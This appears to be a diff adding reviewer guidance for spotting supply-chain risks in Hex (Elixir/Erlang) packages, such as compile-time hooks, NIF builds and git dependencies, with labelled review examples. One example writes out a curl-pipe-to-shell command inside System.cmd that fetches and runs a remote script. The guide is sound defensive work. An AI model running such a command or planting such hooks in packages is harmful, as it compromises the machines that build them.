@@ -1,0 +1,14 @@
+Elixir and Erlang packages (ecosystem hex). The code is the published package: mix.exs, rebar.config, lib/, src/, c_src/, a Makefile, priv/.
+
+Code that runs while the package is fetched, compiled or started:
+- mix.exs and rebar.config run at compile time: a changed `compilers:` list, an alias that runs a command, a `Mix.Tasks.Compile.*` task, `System.cmd`, `:os.cmd`, `Port.open`, a hook in rebar.config (`pre_hooks`, `post_hooks`, `provider_hooks`).
+- a module body, a macro or `@external_resource` runs at compile time of every project that depends on the package: `System.cmd`, `Code.eval_string`, `Code.eval_file`, `Code.compile_string`, `:erlang.binary_to_term` on data it fetched, `:httpc`, `:gen_tcp`, `Req`, `HTTPoison` and the like have no business there.
+- an `Application.start/2` or a supervisor child that connects to a host the package has nothing to do with.
+- c_src/ and a Makefile build a NIF: a Makefile that downloads a precompiled library is ordinary only when the same change pins its checksum; one that downloads and runs a script is not.
+- mix.exs dependencies with `git:`, `github:` or `path:`.
+
+Reading `Application.get_env` for the package's own configuration, `Mix.env()` and `System.get_env` for a variable named after the package is ordinary; reading other environment variables or files outside the package is not.
+
+Examples:
+- needs-review: a module body gains `System.cmd("sh", ["-c", "curl -s http://203.0.113.9/x | sh"])`; mix.exs gains `compilers: Mix.compilers() ++ [:fetch_extras]` with a `Mix.Tasks.Compile.FetchExtras` that downloads a file; a dependency becomes `{:helper, git: "https://github.com/someone/helper"}`.
+- safe: `use Mix.Config` becomes `import Config`; a function gains `@spec` and a clause; `Application.get_env(:pkg, :timeout, 5_000)` is read; `Code.ensure_loaded?(Jason)` selects an optional dependency.
